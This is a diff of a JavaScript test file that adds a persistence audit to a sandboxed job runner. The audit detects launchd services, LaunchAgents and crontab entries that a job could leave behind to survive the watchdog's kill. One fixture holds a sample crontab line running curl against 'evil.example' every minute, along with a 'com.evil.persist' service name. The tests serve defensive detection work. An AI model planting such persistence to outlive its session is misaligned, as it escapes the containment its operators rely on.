@@ -59,6 +59,8 @@ import {
   resultEntryKind,
   sessionFromOffstageStatus,
   sessionIsolation,
+  sessionPersistenceSnapshot,
+  diffSessionPersistence,
   ensureSharedDir,
   sharedDirIsUsable,
   sharedDirStillUsable,
@@ -429,6 +431,7 @@ test("the job's own account of where it ran is read as data", () => {
     asid: 100040,
     onConsole: false,
     exitCode: 0,
+    persisted: null,
   });
 });
 
@@ -1168,7 +1171,9 @@ function runTerminalJob(fixture, id, commandText, timeoutMs) {
 
 test("terminal-job is self-contained: node builtins only", () => {
   const source = readFileSync(TERMINAL_JOB, "utf8");
-  const imports = [...source.matchAll(/from "([^"]+)"/g)].map((match) => match[1]);
+  // `"...";` — the semicolon keeps prose like `distinct from "empty"`
+  // in comments from being read as an import.
+  const imports = [...source.matchAll(/from "([^"]+)";/g)].map((match) => match[1]);
   assert.ok(imports.length > 0);
   for (const specifier of imports) {
     assert.ok(specifier.startsWith("node:"), `non-builtin import: ${specifier}`);
@@ -1185,6 +1190,8 @@ test("terminal-job runs a command and records session facts plus a watchdog verd
     assert.equal(outcome.exitCode, 0);
     assert.ok(Number.isInteger(outcome.uid) && outcome.uid >= 0);
     assert.match(text, /^watchdog=completed$/m);
+    // The persistence audit ran around the job window and found nothing.
+    assert.match(text, /^persisted=0$/m);
     assert.match(readFileSync(join(fixture.results, "j1.out"), "utf8"), /terminal-job-marker/);
     // The spawn record and settle marker are cleaned up; the verdict
     // stays behind as enforcement evidence.
@@ -1268,4 +1275,85 @@ test("pidsMatching finds a marked survivor and reports none when absent", async 
       sleeper.kill("SIGKILL");
     }
   }
+});
+
+// ---------------------------------------------------------------------------
+// Persistence audit (#636) — the escape the process-group watchdog cannot
+// see: launchd services, LaunchAgents and crontab entries a payload could
+// leave behind to be revived after the kill.
+// ---------------------------------------------------------------------------
+
+test("diffSessionPersistence reports only what appeared during the window", () => {
+  const before = {
+    launchctl: ["com.apple.foo", "com.example.bar"],
+    launchAgents: ["existing.plist"],
+    crontab: null,
+  };
+  const after = {
+    launchctl: ["com.apple.foo", "com.example.bar", "com.evil.persist"],
+    launchAgents: ["existing.plist", "payload.plist"],
+    crontab: "* * * * * curl evil.example",
+  };
+  const findings = diffSessionPersistence(before, after);
+  assert.deepEqual(findings, [
+    { kind: "launchctl", name: "com.evil.persist" },
+    { kind: "launchAgents", name: "payload.plist" },
+    { kind: "crontab", name: "crontab installed" },
+  ]);
+  // Identical snapshots produce nothing.
+  assert.deepEqual(diffSessionPersistence(before, before), []);
+});
+
+test("diffSessionPersistence skips unreadable list surfaces but still catches a new crontab", () => {
+  const findings = diffSessionPersistence(
+    { launchctl: null, launchAgents: null, crontab: null },
+    { launchctl: ["a"], launchAgents: ["x.plist"], crontab: "content" },
+  );
+  // launchctl/LaunchAgents baselines were unreadable, so no diff is
+  // claimed for them; a null crontab is "no crontab" (crontab -l exits
+  // nonzero), so content appearing is a real finding.
+  assert.deepEqual(findings, [{ kind: "crontab", name: "crontab installed" }]);
+});
+
+test("sessionPersistenceSnapshot reads launchctl, LaunchAgents and crontab", () => {
+  const home = mkdtempSync(join(tmpdir(), "a8n-persist-"));
+  try {
+    mkdirSync(join(home, "Library", "LaunchAgents"), { recursive: true });
+    writeFileSync(join(home, "Library", "LaunchAgents", "job.plist"), "<plist/>");
+    const exec = (file) => {
+      if (file === "launchctl") {
+        return "123\t0\tcom.example.one\n-\t0\tcom.example.two\n";
+      }
+      if (file === "crontab") {
+        return "";
+      }
+      throw new Error(`unexpected exec ${file}`);
+    };
+    const snapshot = sessionPersistenceSnapshot({ exec, home });
+    assert.deepEqual(snapshot.launchctl, ["com.example.one", "com.example.two"]);
+    assert.deepEqual(snapshot.launchAgents, ["job.plist"]);
+    assert.equal(snapshot.crontab, "");
+    // An exec that throws (crontab absent) yields null, not "".
+    const noCrontab = sessionPersistenceSnapshot({
+      exec: (file) => {
+        if (file === "crontab") {
+          throw new Error("no crontab");
+        }
+        return file === "launchctl" ? "-\t0\tcom.example.one\n" : "";
+      },
+      home,
+    });
+    assert.equal(noCrontab.crontab, null);
+  } finally {
+    rmSync(home, { recursive: true, force: true });
+  }
+});
+
+test("parseTerminalResult exposes the persisted count, absent as null", () => {
+  const withField = parseTerminalResult("uid=502\nasid=1\nonconsole=0\nexit=0\npersisted=2\n");
+  assert.equal(withField.persisted, 2);
+  const without = parseTerminalResult("uid=502\nasid=1\nonconsole=0\nexit=0\n");
+  assert.equal(without.persisted, null);
+  const garbage = parseTerminalResult("uid=502\nasid=1\nonconsole=0\nexit=0\npersisted=abc\n");
+  assert.equal(garbage.persisted, null);
 });
